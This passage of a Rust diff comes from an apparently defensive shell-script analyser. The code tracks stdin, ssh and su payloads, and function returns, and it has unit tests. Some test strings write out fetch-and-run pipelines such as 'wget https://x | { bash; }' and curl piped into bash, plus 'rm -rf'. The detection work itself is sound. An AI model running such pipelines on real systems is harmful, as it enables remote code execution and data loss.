                 let inline = args.iter().any(|a| {
@@ -1727,9 +2298,12 @@ impl Walker<'_> {
             }
             _ => {
                 // A script this command wrote, run by path (`./x.sh`).
-                let first = inv.argv.first()?;
-                if first.as_str().is_some_and(|t| t.contains('/')) {
-                    if let Some(src) = inv.path(first).and_then(|p| sc.files.get(&p).cloned()) {
+                if let Some(first) = inv.argv.first() {
+                    if let Some(src) = inv
+                        .path(first)
+                        .filter(|_| first.as_str().is_some_and(|t| t.contains('/')))
+                        .and_then(|p| sc.files.get(&p).cloned())
+                    {
                         if src.starts_with("#!")
                             && !src.lines().next().is_some_and(|l| l.contains("sh"))
                         {
@@ -1741,7 +2315,7 @@ impl Walker<'_> {
                 }
             }
         }
-        None
+        (None, flow)
     }
 
     fn cd(&mut self, name: &str, args: &[Arg], assigns: &[(String, Arg)], sc: &mut Scope) {
@@ -2047,7 +2621,7 @@ impl Walker<'_> {
             // read the entire program again from the same descriptor.
             let mut inner = sc.clone();
             inner.fds.remove(&0);
-            self.payload(src, &mut inner, true, "shell-payload");
+            self.payload(src, &mut inner, false, "shell-payload");
         }
         if input.has_unknown() {
             self.out.note("shell-stdin");
@@ -2057,46 +2631,189 @@ impl Walker<'_> {
     /// `ssh host 'cmd'` / `ssh host <<EOF`: a shell on another machine. Its
     /// cwd and variables are unknown. ssh forwards its stdin to the remote
     /// side, unless `-n`, or `-f` which implies it, reads `/dev/null`.
-    fn ssh(&mut self, inv: &Invocation, _sc: &mut Scope) {
-        let args = inv.args();
-        let with_arg = [
-            "-b", "-c", "-D", "-E", "-e", "-F", "-I", "-i", "-J", "-L", "-l", "-m", "-O", "-o",
-            "-p", "-Q", "-R", "-S", "-W", "-w", "-B",
-        ];
-        let mut i = 0;
-        let mut forwards = true;
-        while i < args.len() {
-            let Some(t) = args[i].as_str() else { break };
-            if with_arg.contains(&t) {
-                i += 2;
-            } else if t.starts_with('-') && t.len() > 1 {
-                if nulls_stdin(t, &with_arg) {
-                    forwards = false;
-                }
-                i += 1;
-            } else {
+    /// The remote command inherits the input and its producers. With no
+    /// remote command, the login shell reads that input as its program
+    /// (loom-guard#171).
+    fn ssh(&mut self, inv: &Invocation, stdin_producers: &[String]) {
+        let mut rest = inv.args();
+        let mut saw_host = false;
+        let mut stdin_null = None;
+        let mut fork_after_auth = None;
+        let mut no_session = None;
+        while let [arg, tail @ ..] = rest {
+            let word = arg.as_str();
+            if word == Some("--") {
+                // Before the destination, the next word is the host. After
+                // it, every remaining word belongs to the remote command.
+                rest = if saw_host {
+                    tail
+                } else {
+                    tail.get(1..).unwrap_or(&[])
+                };
                 break;
             }
+            let Some(flags) = word
+                .and_then(|t| t.strip_prefix('-'))
+                .filter(|t| !t.is_empty())
+            else {
+                if saw_host {
+                    break;
+                }
+                saw_host = true;
+                rest = tail;
+                continue;
+            };
+            rest = tail;
+            let mut flags = flags.chars();
+            while let Some(flag) = flags.next() {
+                match flag {
+                    'G' => return, // OpenSSH prints its configuration and exits.
+                    'n' => stdin_null = Some(true),
+                    'f' => fork_after_auth = Some(true),
+                    'N' => no_session = Some(true),
+                    's' => {
+                        // The subsystem flag also sets SessionType. OpenSSH
+                        // rejects combining it with a sessionless mode.
+                        no_session.get_or_insert(false);
+                    }
+                    // An option operand consumes the rest of its cluster or
+                    // the next word, including any flag-looking characters.
+                    c if "BDEFIJLOPQRSWbceilmopw".contains(c) => {
+                        let operand = if flags.as_str().is_empty() {
+                            rest.split_off_first().and_then(Arg::as_str)
+                        } else {
+                            Some(flags.as_str())
+                        };
+                        if c == 'o' {
+                            // Each configuration keyword uses its first value.
+                            match operand.and_then(ssh_config_option) {
+                                Some(SshConfigOption::StdinNull(value)) => {
+                                    stdin_null.get_or_insert(value);
+                                }
+                                Some(SshConfigOption::ForkAfterAuthentication(value)) => {
+                                    fork_after_auth.get_or_insert(value);
+                                }
+                                Some(SshConfigOption::NoSession(value)) => {
+                                    no_session.get_or_insert(value);
+                                }
+                                None => {}
+                            }
+                        }
+                        break;
+                    }
+                    _ => {}
+                }
+            }
         }
-        let rest = args.get(i + 1..).unwrap_or(&[]);
-        let mut remote = Scope::default();
+        if no_session == Some(true) {
+            return;
+        }
+        // Both the configuration keyword and its short flag, -f, imply -n.
+        let forwards = stdin_null != Some(true) && fork_after_auth != Some(true);
+        let mut remote = Scope {
+            pipe_context: PipeContext::Forwarded,
+            ..Scope::default()
+        };
         if rest.is_empty() {
-            // `ssh h <<EOF`: a login shell reading its program from stdin.
+            // `ssh h <<EOF`, `curl … | ssh h`: a login shell reading its
+            // program from stdin. Which shell the host runs is unknown, so
+            // the walk records it as the generic one, on the input ssh
+            // forwards and piped from the stage ssh reads, ahead of the
+            // program it reads.
             if forwards {
+                let mut login = Invocation::new(vec![Arg::lit("sh")], None);
+                login.stdin = inv.stdin.clone();
+                login.set_pipe_producers(stdin_producers, None);
+                self.out.invocations.push(login);
                 self.stdin_payload(inv, &mut remote);
             }
             return;
         }
         // The remote command reads what this one does.
         if forwards {
-            remote.set_stdin(inv.stdin.clone());
+            remote.set_stdin(InputBinding {
+                value: inv.stdin.clone(),
+                producers: stdin_producers.to_vec(),
+            });
         }
         let words: Option<Vec<&str>> = rest.iter().map(Arg::as_str).collect();
         match words {
             Some(w) => {
-                self.payload(&w.join(" "), &mut remote, true, "shell-payload");
+                self.payload(&w.join(" "), &mut remote, false, "shell-payload");
             }
             None => self.out.note("shell-payload-computed"),
+        }
+    }
+
+    /// `su -c '…'`, `su`: a shell as another user. su runs the executable it
+    /// selects: the one `-s` names, `$SHELL` where the environment is kept,
+    /// else the user's shell, which is not known and stands as `sh`. That
+    /// executable takes `-c` and the program, then the words after the user,
+    /// so a program is read as shell code only where it is a shell. su hands
+    /// its stdin on to the selected executable. When the executable is
+    /// unknown, the walk records `su-shell` and visits the program without
+    /// attributing the inherited pipes to its commands.
+    fn su(&mut self, inv: &Invocation, sc: &Scope, stdin_producers: &[String]) {
+        let Some(run) = su_run(inv.args()) else {
+            return;
+        };
+        let shell = match run.shell {
+            Some(named) => named,
+            None if run.preserved => inv
+                .assign("SHELL")
+                .cloned()
+                .or_else(|| {
+                    sc.vars
+                        .get("SHELL")
+                        .or(sc.inherited_shell.as_ref())
+                        .map(|v| Arg::lit(v))
+                })
+                .unwrap_or_else(|| Arg::unknown("$SHELL")),
+            None => Arg::lit("sh"),
+        };
+        let known = shell.text.is_some();
+        if !known {
+            self.out.note("su-shell");
+        }
+        let mut started = Invocation::new(vec![shell], inv.cwd.clone());
+        started.via = inv.via.clone();
+        started.via.push("su");
+        started.stdin = inv.stdin.clone();
+        let is_shell = started.name().is_some_and(|n| SHELLS.contains(&n));
+        // Shells outside `SHELLS` that take a program with `-c` too.
+        let takes_program = is_shell
+            || started
+                .name()
+                .is_some_and(|n| ["rbash", "csh", "tcsh", "yash", "posh"].contains(&n));
+        let mut inner = sc.clone();
+        inner.pipe_context = PipeContext::Forwarded;
+        if !known {
+            for input in inner.fds.values_mut() {
+                input.producers.clear();
+            }
+        }
+        match run.command {
+            Some(command) if takes_program || !known => match command.as_str() {
+                Some(src) => {
+                    self.payload(src, &mut inner, false, "shell-payload");
+                }
+                None => self.out.note("shell-payload-computed"),
+            },
+            command => {
+                if let Some(command) = command {
+                    started.argv.extend([Arg::lit("-c"), command]);
+                }
+                started.argv.extend(run.args);
+                if known {
+                    started.set_pipe_producers(stdin_producers, None);
+                }
+                if is_shell {
+                    self.shell(&started, &mut inner);
+                } else if !known {
+                    self.stdin_payload(&started, &mut inner);
+                }
+                self.out.invocations.push(started);
+            }
         }
     }
 
@@ -2133,7 +2850,6 @@ impl Walker<'_> {
                 "xargs" => {
                     let at = self.peel_xargs(&args, &mut xargs_replace);
                     if at.is_some() {
-                        inv.runtime_args = true;
                         if let Some(Stdin::Text(t)) = inv.stdin.take() {
                             inv.xargs_input = Some(t);
                         }
@@ -2410,7 +3126,6 @@ impl Walker<'_> {
                 let mut e = Invocation::new(argv, inv.cwd.clone());
                 e.assigns = inv.assigns.clone();
                 e.via = vec!["find"];
-                e.runtime_args = true;
                 extra.push(e);
             }
             i = end + 1;
@@ -2425,42 +3140,41 @@ struct Redirs {
     fails: bool,
     /// `> >(cmd)`: walked after the command, fed its output, with the
     /// descriptors bound to its left.
-    out_procsubs: Vec<(HashMap<i32, Stdin>, Node)>,
+    out_procsubs: Vec<(Descriptors, Node)>,
     /// What each descriptor a redirect binds holds: the text of a `<<` or
     /// `<<<` on it, or unknown. An absent entry leaves the fd inherited.
     /// A later `<&N` on the same command copies
     /// it, and a bare `exec` keeps it for the rest of the shell.
-    fds: HashMap<i32, Stdin>,
+    fds: Descriptors,
     /// Descriptors first touched as the source of a move. No destination
     /// saved their original bindings for restoration in the calling shell.
     moved_from_scope: HashSet<i32>,
     /// What the command reads after `0<&0`: fd 0 as it already was, which
     /// is not a binding to restore, so it stays out of `fds`.
-    inherited: Option<Stdin>,
+    inherited: Option<InputBinding>,
 }
 
 impl Redirs {
     /// The bindings set so far: what the next redirection's expansion sees.
-    fn bound(&self) -> HashMap<i32, Stdin> {
-        let moved = self.moved_from_scope.iter().map(|fd| (*fd, Stdin::Unknown));
+    fn bound(&self) -> Descriptors {
+        let closed = InputBinding::redirected(Stdin::Unknown);
+        let moved = self.moved_from_scope.iter().map(|fd| (*fd, closed.clone()));
         let set = self.fds.iter().map(|(fd, input)| (*fd, input.clone()));
         moved.chain(set).collect()
     }
 
-    /// A copy reads the latest binding, falling back to the incoming pipe
-    /// for fd 0 or a descriptor kept open by exec.
-    fn held(&self, fd: i32, sc: &Scope, stdin: Option<&Stdin>) -> Stdin {
+    /// A copy reads the latest binding, falling back to the inherited one.
+    fn held(&self, fd: i32, sc: &Scope) -> InputBinding {
         self.binding(fd)
-            .or_else(|| stdin.filter(|_| fd == 0).cloned())
             .or_else(|| sc.fds.get(&fd).cloned())
-            .unwrap_or(Stdin::Unknown)
+            .unwrap_or_else(|| InputBinding::redirected(Stdin::Unknown))
     }
 
-    fn binding(&self, fd: i32) -> Option<Stdin> {
+    fn binding(&self, fd: i32) -> Option<InputBinding> {
         self.fds.get(&fd).cloned().or_else(|| {
             self.moved_from_scope
                 .contains(&fd)
-                .then_some(Stdin::Unknown)
+                .then(|| InputBinding::redirected(Stdin::Unknown))
         })
     }
 
@@ -2469,10 +3183,11 @@ impl Redirs {
     /// move in a child only shadows the parent's binding temporarily.
     fn apply_moves(&mut self, sc: &mut Scope, same_shell: bool) {
         for &fd in &self.moved_from_scope {
+            let closed = InputBinding::redirected(Stdin::Unknown);
             if same_shell {
-                sc.fds.insert(fd, Stdin::Unknown);
+                sc.fds.insert(fd, closed);
             } else {
-                self.fds.entry(fd).or_insert(Stdin::Unknown);
+                self.fds.entry(fd).or_insert(closed);
             }
         }
     }
@@ -2646,21 +3361,202 @@ fn skip_opts(
     Some(i + positional)
 }
 
-/// Whether an ssh option word is `-n` or `-f`, which stop it forwarding its
-/// stdin: a lone flag, or a letter of a cluster (`-nq`) before the first
-/// one that takes an operand (`-o`, the rest of the word being that operand).
-fn nulls_stdin(word: &str, with_arg: &[&str]) -> bool {
-    let Some(short) = word.strip_prefix('-') else {
-        return false;
+enum SshConfigOption {
+    StdinNull(bool),
+    ForkAfterAuthentication(bool),
+    NoSession(bool),
+}
+
+fn ssh_config_option(option: &str) -> Option<SshConfigOption> {
+    let option = option.trim_matches([' ', '\t', '\r', '\n', '\x0c']);
+    let (key, value) = option.split_at(option.find([' ', '\t', '='])?);
+    let parse = match key.to_ascii_lowercase().as_str() {
+        "stdinnull" => SshConfigOption::StdinNull,
+        "forkafterauthentication" => SshConfigOption::ForkAfterAuthentication,
+        "sessiontype" => SshConfigOption::NoSession,
+        _ => return None,
     };
-    for c in short.chars() {
-        match c {
-            'n' | 'f' => return true,
-            c if with_arg.iter().any(|o| o.len() == 2 && o.ends_with(c)) => return false,
-            _ => {}
+    let value = value.trim_start_matches([' ', '\t']);
+    let value = value
+        .strip_prefix('=')
+        .unwrap_or(value)
+        .trim_start_matches([' ', '\t']);
+    let mut word = String::new();
+    let mut quote = None;
+    for (i, ch) in value.char_indices() {
+        match (quote, ch) {
+            // These keywords only accept fixed words without escaped characters.
+            (_, '\\') => return None,
+            (Some(open), ch) if ch == open => quote = None,
+            (None, '\'' | '"') => quote = Some(ch),
+            (None, ' ' | '\t') => {
+                let tail = value[i..].trim_start_matches([' ', '\t']);
+                if !tail.is_empty() && !tail.starts_with('#') {
+                    return None;
+                }
+                break;
+            }
+            _ => word.push(ch),
         }
     }
-    false
+    if quote.is_some() {
+        return None;
+    }
+    let word = word.to_ascii_lowercase();
+    if key.eq_ignore_ascii_case("SessionType") {
+        return match word.as_str() {
+            "none" => Some(parse(true)),
+            "default" | "subsystem" => Some(parse(false)),
+            _ => None,
+        };
+    }
+    match word.as_str() {
+        "yes" | "true" => Some(parse(true)),
+        "no" | "false" => Some(parse(false)),
+        _ => None,
+    }
+}
+
+/// What `su` runs (util-linux): the shell, with the words after the user as
+/// its own arguments, or with `-c` and the program that option names.
+struct Su {
+    /// The program of `-c`, `--command` or `--session-command`.
+    command: Option<Arg>,
+    /// The operand of `-s` / `--shell`.
+    shell: Option<Arg>,
+    /// The words after the user, which the shell takes as its arguments.
+    args: Vec<Arg>,
+    /// `-m` / `-p` / `--preserve-environment` keeps the environment, so the
+    /// shell is `$SHELL`. A login shell (`-`, `-l`, `--login`) sets it again.
+    preserved: bool,
+}
+
+/// su's long options, and whether each takes an operand.
+const SU_LONG_OPTIONS: &[(&str, bool)] = &[
+    ("command", true),
+    ("session-command", true),
+    ("shell", true),
+    ("group", true),
+    ("supp-group", true),
+    ("whitelist-environment", true),
+    ("user", true),
+    ("fast", false),
+    ("login", false),
+    ("preserve-environment", false),
+    ("pty", false),
+    ("help", false),
+    ("version", false),
+];
+
+/// The long option `name` spells, as `getopt_long` matches it: exactly, or
+/// as the prefix of one option only.
+fn su_long_option(name: &str) -> Option<(&'static str, bool)> {
+    if let Some(exact) = SU_LONG_OPTIONS.iter().find(|o| o.0 == name) {
+        return Some(*exact);
+    }
+    let mut matching = SU_LONG_OPTIONS.iter().filter(|o| o.0.starts_with(name));
+    let first = *matching.next()?;
+    matching.next().is_none().then_some(first)
+}
+
+/// What `su` runs, reading options as util-linux 2.39 does: anywhere before
+/// `--`, past the user too. `None`: su exits before running anything
+/// (`--help`, `--version`, `-u`, which only runuser takes, an unknown or
+/// ambiguous option, or an operand missing or not wanted).
+fn su_run(args: &[Arg]) -> Option<Su> {
+    let mut su = Su {
+        command: None,
+        shell: None,
+        args: Vec::new(),
+        preserved: false,
+    };
+    let mut login = false;
+    let mut operands: Vec<Arg> = Vec::new();
+    let mut only_operands = false;
+    let mut i = 0;
+    while let Some(a) = args.get(i) {
+        i += 1;
+        // A word the walk cannot read may be anything: an operand.
+        let Some(t) = a.as_str() else {
+            operands.push(a.clone());
+            continue;
+        };
+        if only_operands || !t.starts_with('-') || t == "-" {
+            operands.push(a.clone());
+        } else if t == "--" {
+            only_operands = true;
+        } else if let Some(long) = t.strip_prefix("--") {
+            let (name, attached) = match long.split_once('=') {
+                Some((n, v)) => (n, Some(v)),
+                None => (long, None),
+            };
+            let (name, takes_operand) = su_long_option(name)?;
+            let operand = if takes_operand {
+                Some(option_operand(attached, args, &mut i)?)
+            } else if attached.is_some() {
+                return None;
+            } else {
+                None
+            };
+            match name {
+                "command" | "session-command" => su.command = operand,
+                "shell" => su.shell = operand,
+                "preserve-environment" => su.preserved = true,
+                "login" => login = true,
+                "help" | "version" | "user" => return None,
+                _ => {}
+            }
+        } else {
+            // A cluster of short options. One that takes an operand takes the
+            // rest of the cluster, or else the next word.
+            let mut rest = &t[1..];
+            while !rest.is_empty() {
+                let c = rest.chars().next().unwrap();
+                rest = &rest[c.len_utf8()..];
+                match c {
+                    'c' | 's' | 'g' | 'G' | 'w' => {
+                        let operand =
+                            option_operand(Some(rest).filter(|r| !r.is_empty()), args, &mut i)?;
+                        rest = "";
+                        match c {
+                            'c' => su.command = Some(operand),
+                            's' => su.shell = Some(operand),
+                            _ => {}
+                        }
+                    }
+                    'l' => login = true,
+                    'm' | 'p' => su.preserved = true,
+                    'f' | 'P' => {}
+                    _ => return None,
+                }
+            }
+        }
+    }
+    // The first operand may be a lone `-`, a login shell; the next is the
+    // user; what is left, the shell takes as its own arguments.
+    let mut operands = operands.into_iter();
+    if operands.next().is_some_and(|a| a.is("-")) {
+        login = true;
+        operands.next();
+    }
+    su.args = operands.collect();
+    if login {
+        su.preserved = false;
+    }
+    Some(su)
+}
+
+/// The operand of an option: the text attached to it (`-cCMD`,
+/// `--command=CMD`), else the next word.
+fn option_operand(attached: Option<&str>, args: &[Arg], i: &mut usize) -> Option<Arg> {
+    match attached {
+        Some(t) => Some(Arg::lit(t)),
+        None => {
+            let a = args.get(*i).cloned();
+            *i += 1;
+            a
+        }
+    }
 }
 
 #[cfg(test)]
@@ -2674,6 +3570,7 @@ mod tests {
             &parse::parse_program(src).unwrap(),
             Some(cwd),
             Some("/home/u"),
+            None,
             &exists,
             &enterable,
             &|p: &str| p.to_owned(),
@@ -2699,6 +3596,49 @@ mod tests {
             .position(|n| n == cmd)
             .unwrap_or_else(|| panic!("{cmd} not in {:?}", names(w)));
         w.invocations[i].cwd.clone()
+    }
+
+    /// What each `read` of a walk reads: its variable and its input, by
+    /// variable.
+    fn reads(w: &Walk) -> Vec<(String, Option<Stdin>)> {
+        let mut reads: Vec<_> = w
+            .invocations
+            .iter()
+            .filter(|i| i.name() == Some("read"))
+            .map(|i| {
+                (
+                    i.args()
+                        .iter()
+                        .find(|a| !a.is_option())
+                        .map(|a| a.raw.clone())
+                        .unwrap_or_default(),
+                    i.stdin.clone(),
+                )
+            })
+            .collect();
+        reads.sort_by(|a, b| a.0.cmp(&b.0));
+        reads
+    }
+
+    fn text(t: &str) -> Option<Stdin> {
+        Some(Stdin::Text(t.to_owned()))
+    }
+
+    /// The status the program leaves, when the walk knows it.
+    fn status_of(src: &str) -> Option<bool> {
+        let exists = |p: &str| !p.contains("missing");
+        let enterable = |p: &str| exists(p) && !p.contains("unenterable");
+        walk_flow(
+            &parse::parse_program(src).unwrap(),
+            Some("/s"),
+            Some("/home/u"),
+            None,
+            &exists,
+            &enterable,
+            &|p: &str| p.to_owned(),
+        )
+        .1
+        .status
     }
 
     #[test]
@@ -2843,6 +3783,273 @@ mod tests {
         assert!(!names(&w).contains(&"echo x".to_string()));
     }
 
+    /// loom-guard#152: a `return` ends the function's invocation, so a
+    /// definition written after it never exists, and a later call still
+    /// finds the one from before (checked with an inert reader on bash
+    /// 5.2.21).
+    #[test]
+    fn a_definition_after_a_return_is_never_selected() {
+        for call in [
+            "true && setup; report <<<marker",
+            "if true; then setup; fi; report <<<marker",
+        ] {
+            let src = format!(
+                "report() {{ read -r before; }}; \
+                 setup() {{ return 0; report() {{ read -r after; }}; }}; {call}"
+            );
+            assert_eq!(reads(&run(&src, "/s")), [("before".into(), text("marker"))], "{call}");
+        }
+    }
+
+    /// loom-guard#152: a function that may finish on different paths leaves
+    /// the definition of the path it finished on. A caller joined by `&&`,
+    /// by `||` or an `if` arm sees the one of the status it runs with; a
+    /// later command can see either. Each `read` reads only its own
+    /// markers: no reader gets the other path's.
+    #[test]
+    fn a_call_leaves_the_definition_of_the_status_it_finished_with() {
+        let with_return = "setup() {
+            if condition; then
+                report() { read -r failed; }
+                return 1
+            fi
+            report() { read -r succeeded; }
+            return 0
+        }";
+        // The same, falling through on a known final status.
+        let falling = "setup() {
+            if condition; then
+                report() { read -r failed; }
+                false
+            else
+                report() { read -r succeeded; }
+                true
+            fi
+        }";
+        let both = |marker: &str| {
+            vec![
+                ("failed".into(), text(marker)),
+                ("succeeded".into(), text(marker)),
+            ]
+        };
+        for setup in [with_return, falling] {
+            // A condition the walk cannot tell: either exit is possible.
+            let unknown = [
+                ("setup && report <<<success", vec![("succeeded".into(), text("success"))]),
+                ("setup || report <<<failure", vec![("failed".into(), text("failure"))]),
+                (
+                    "if setup; then report <<<then; else report <<<else; fi",
+                    vec![
+                        ("failed".into(), text("else")),
+                        ("succeeded".into(), text("then")),
+                    ],
+                ),
+                ("setup; report <<<later", both("later")),
+            ];
+            for (call, expected) in unknown {
+                let src = format!("{setup}; {call}");
+                assert_eq!(reads(&run(&src, "/s")), expected, "{call}");
+            }
+            // A condition the walk knows: it leaves one exit, and a
+            // continuation that cannot run is judged from that one alone.
+            for (call, reader, marker) in [
+                ("setup && report <<<failure", "failed", "failure"),
+                ("setup; report <<<later", "failed", "later"),
+            ] {
+                let src = format!("condition() {{ true; }}; {setup}; {call}");
+                assert_eq!(reads(&run(&src, "/s")), [(reader.into(), text(marker))], "{call}");
+            }
+            for (call, reader, marker) in [
+                ("setup || report <<<failure", "succeeded", "failure"),
+                ("setup; report <<<later", "succeeded", "later"),
+            ] {
+                let src = format!("condition() {{ false; }}; {setup}; {call}");
+                assert_eq!(reads(&run(&src, "/s")), [(reader.into(), text(marker))], "{call}");
+            }
+        }
+        // After a conditional join a later call can run either body, and
+        // the other call sees only its own arm's.
+        let w = run(
+            &format!("{with_return}; if setup; then report <<<then; fi; setup; report <<<later"),
+            "/s",
+        );
+        assert_eq!(
+            reads(&w),
+            [
+                ("failed".into(), text("later")),
+                ("succeeded".into(), text("then")),
+                ("succeeded".into(), text("later")),
+            ]
+        );
+    }
+
+    /// loom-guard#152: a `return` ends the current invocation wherever it is
+    /// written, so what follows it in the function never runs. Where Bash
+    /// goes on past one, the walk does too.
+    #[test]
+    fn a_return_ends_the_invocation() {
+        let reached = |body: &str, setup: &str| {
+            names(&run(&format!("{setup}f() {{ {body}; touch a; }}; f"), "/s"))
+                .contains(&"touch a".to_owned())
+        };
+        // Ends it: plain, under a condition, a `!`, a loop or a `case` arm.
+        for body in [
+            "return 0",
+            "return 1",
+            "return",
+            "if true; then return 1; fi",
+            "if false; then :; else return 1; fi",
+            "! return 0",
+            "for i in 1 2; do return 2; done",
+            "while true; do return 0; done",
+            "case x in x) return 3 ;; esac",
+            "true && return 0",
+            "false || return 0",
+            "builtin return 7",
+            "eval 'return 0'",
+        ] {
+            assert!(!reached(body, ""), "{body}");
+        }
+        // In a condition: the statement is left at once, and what follows
+        // it never runs. (The branches are judged all the same, as any
+        // branch that cannot run is.)
+        for src in [
+            "f() { if return 0; then touch b; fi; touch a; }; f",
+            "f() { if return 0; then touch b; else touch c; fi; touch a; }; f",
+            "f() { while return 0; do touch b; done; touch a; }; f",
+            "f() { until return 0; do touch b; done; touch a; }; f",
+        ] {
+            let n = names(&run(src, "/s"));
+            assert!(!n.contains(&"touch a".to_string()), "{src}: {n:?}");
+        }
+        // Goes on: a `return` that may be skipped, a command that merely
+        // fails, a callee's return, a `return` in a subshell or a pipeline
+        // stage, one that a failed redirect stops, and one that names a
+        // function.
+        for (body, setup) in [
+            ("if condition; then return 1; fi", ""),
+            ("false && return 0", ""),
+            ("true || return 0", ""),
+            ("condition && return 0", ""),
+            ("while condition; do return 0; done", ""),
+            ("until condition; do return 0; done", ""),
+            ("for i in $items; do return 0; done", ""),
+            ("false", ""),
+            ("cd /unenterable", ""),
+            ("g", "g() { return 1; }; "),
+            ("g", "g() { cd /unenterable; }; "),
+            ("( return 0 )", ""),
+            ("{ return 3; } | cat", ""),
+            ("return 0 </missing", ""),
+            ("return", "return() { :; }; "),
+        ] {
+            assert!(reached(body, setup), "{body}");
+        }
+        let n = names(&run("f() { return 0 & touch a; }; f", "/s"));
+        assert!(n.contains(&"touch a".to_string()), "{n:?}");
+        // In a subshell or a pipeline stage the `return` ends that shell:
+        // what follows it there never runs either.
+        for body in [
+            "( return 0; touch b ); touch a",
+            "{ return 3; touch b; } | cat; touch a",
+        ] {
+            let n = names(&run(&format!("f() {{ {body}; }}; f"), "/s"));
+            assert!(n.contains(&"touch a".to_string()), "{body}: {n:?}");
+            assert!(!n.contains(&"touch b".to_string()), "{body}: {n:?}");
+        }
+        // Outside a function bash reports an error and goes on.
+        for src in [
+            "return 0; touch a",
+            "eval 'return 0'; touch a",
+            "bash -c 'return 0; touch a'",
+            "printf 'return 0\\ntouch a\\n' | bash",
+            "( return 0; touch a )",
+        ] {
+            assert!(names(&run(src, "/s")).contains(&"touch a".to_string()), "{src}");
+        }
+        // A sourced file is an invocation of its own: a `return` ends it,
+        // not the function that sourced it.
+        let w =
+            run("f() { echo 'return 0; touch b' > /s/s.sh; source /s/s.sh; touch a; }; f", "/s");
+        let n = names(&w);
+        assert!(n.contains(&"touch a".to_string()), "{n:?}");
+        assert!(!n.contains(&"touch b".to_string()), "{n:?}");
+    }
+
+    /// loom-guard#152: what a body binds fd 0 to before it returns is what
+    /// the caller reads after the call, on either exit; a redirect on the
+    /// call itself is gone by then.
+    #[test]
+    fn stdin_bound_before_a_return_survives_the_call() {
+        let w = run(
+            "f() { if condition; then exec <<<'one'; return 0; fi; exec <<<'two'; return 1; }; \
+             f; read -r after",
+            "/s",
+        );
+        let Some(Stdin::Alternatives { mut texts, unknown }) = reads(&w)[0].1.clone() else {
+            panic!("expected both inputs: {:?}", reads(&w));
+        };
+        texts.sort();
+        assert_eq!(texts, ["one", "two"]);
+        assert!(!unknown);
+        assert_eq!(reads(&w).len(), 1);
+        for body in [
+            "exec <<<'inner'; return 0",
+            "return 0",
+            "if condition; then return 1; fi",
+        ] {
+            let src = format!("exec <<<'outer'; f() {{ {body}; }}; f <<< 'call'; read -r after");
+            assert_eq!(reads(&run(&src, "/s")), [("after".into(), text("outer"))], "{body}");
+        }
+        let w = run("f() { exec <<<'inner'; return 0; }; f; read -r after", "/s");
+        assert_eq!(reads(&w), [("after".into(), text("inner"))]);
+    }
+
+    /// loom-guard#152: the status of a `cd` that cannot be entered is its
+    /// command's, through a function, a group or a subshell, negated or
+    /// skipped in a chain; so the walker knows which continuation runs.
+    #[test]
+    fn the_status_of_a_cd_that_cannot_be_entered_is_its_commands() {
+        for src in [
+            "cd /unenterable",
+            "false && cd /unenterable",
+            "f() { cd /unenterable; }; f",
+            "{ cd /unenterable && true; }",
+            "( cd /unenterable )",
+            "eval 'cd /unenterable'",
+            "! true || cd /unenterable",
+        ] {
+            assert_eq!(status_of(src), Some(false), "{src}");
+        }
+        for src in [
+            "! cd /unenterable",
+            "true || cd /unenterable",
+            "f() { ! cd /unenterable; }; f",
+        ] {
+            assert_eq!(status_of(src), Some(true), "{src}");
+        }
+        assert_eq!(status_of("f() { if condition; then cd /unenterable; fi; }; f"), None);
+        // What runs after a success is judged from where the shell is, not
+        // as if the cd had worked.
+        for chain in [
+            "! cd /unenterable && touch x",
+            "true || cd /unenterable && touch x",
+        ] {
+            assert_eq!(cwd_of(&run(chain, "/s"), "touch x").as_deref(), Some("/s"), "{chain}");
+        }
+        for chain in [
+            "cd /unenterable && touch x",
+            "f() { cd /unenterable; }; f && touch x",
+            "false || cd /unenterable && touch x",
+        ] {
+            assert_eq!(
+                cwd_of(&run(chain, "/s"), "touch x").as_deref(),
+                Some("/unenterable"),
+                "{chain}"
+            );
+        }
+    }
+
     #[test]
     fn launchers_peel() {
         let w = run("sudo -u x env -C /t FOO=1 timeout -s 9 5 nice -n 3 rm -rf z", "/s");
@@ -2975,6 +4182,11 @@ mod tests {
         ] {
             assert_eq!(producers(&curl(stage), "bash"), [Some("curl".into())], "{stage}");
         }
+        // Both commands belong to the same local pipeline stage (#76).
+        assert_eq!(
+            producers(&curl("{ bash & bash; }"), "bash"),
+            [Some("curl".into()), Some("curl".into())]
+        );
         // The stage before it, whatever its name.
         assert_eq!(producers("wget https://x | { bash; }", "bash"), [Some("wget".into())]);
         assert_eq!(producers("echo hi | { bash; }", "bash"), [Some("echo".into())]);
@@ -3305,6 +4517,12 @@ mod tests {
                 "exec 3<<<'touch b'; exec 3<<<'touch a'; bash <&3",
                 &["exec", "exec", "touch a", "bash"][..],
             ),
+            // A known successful branch or chain keeps its binding.
+            (
+                "if true; then exec 3<<<'touch a'; fi; bash <&3",
+                &["true", "exec", "touch a", "bash"][..],
+            ),
+            ("true && exec 3<<<'touch a'; bash <&3", &["true", "exec", "touch a", "bash"][..]),
         ] {
             fed(src, "touch a", cmds);
         }
@@ -3333,15 +4551,15 @@ mod tests {
             unknown(&format!("exec 3<<<'touch a'; {rest}"));
         }
         // Not bound for what follows: no `exec`, `builtin exec`, a child
-        // shell, a body not called, or a branch or chain that may not have run.
+        // shell, a body not called, or an unreachable branch or chain.
         for src in [
             "3<<<'touch a'; bash <&3",
             "builtin exec 3<<<'touch a'; bash <&3",
             "(exec 3<<<'touch a'); bash <&3",
             "exec 3<<<'touch a' & bash <&3",
             "f() { exec 3<<<'touch a'; }; bash <&3",
-            "if true; then exec 3<<<'touch a'; fi; bash <&3",
-            "true && exec 3<<<'touch a'; bash <&3",
+            "if false; then exec 3<<<'touch a'; fi; bash <&3",
+            "false && exec 3<<<'touch a'; bash <&3",
         ] {
             unknown(src);
         }
@@ -3979,6 +5197,32 @@ mod tests {
     }
 
     #[test]
+    fn a_literal_fd_0_self_copy_leaves_the_command_reading_what_fd_0_already_held() {
+        let stdin_of = |src: &str| {
+            run(src, "/s")
+                .invocations
+                .into_iter()
+                .find(|i| i.name() == Some("bash"))
+                .unwrap()
+                .stdin
+        };
+        for redirect in ["0<&0", "<&0", "0<&0-", "<&0-"] {
+            assert_eq!(stdin_of(&format!("bash {redirect}")), Some(Stdin::Unknown), "{redirect}");
+        }
+        assert_eq!(run("bash 0<&0", "/s").unresolved, ["shell-stdin"]);
+        for src in [
+            "bash 0<&0 <<<'text'",
+            "bash <<<'text' 0<&0",
+            "exec <<<'text'; bash 0<&0",
+        ] {
+            assert_eq!(stdin_of(src), Some(Stdin::Text("text".into())), "{src}");
+        }
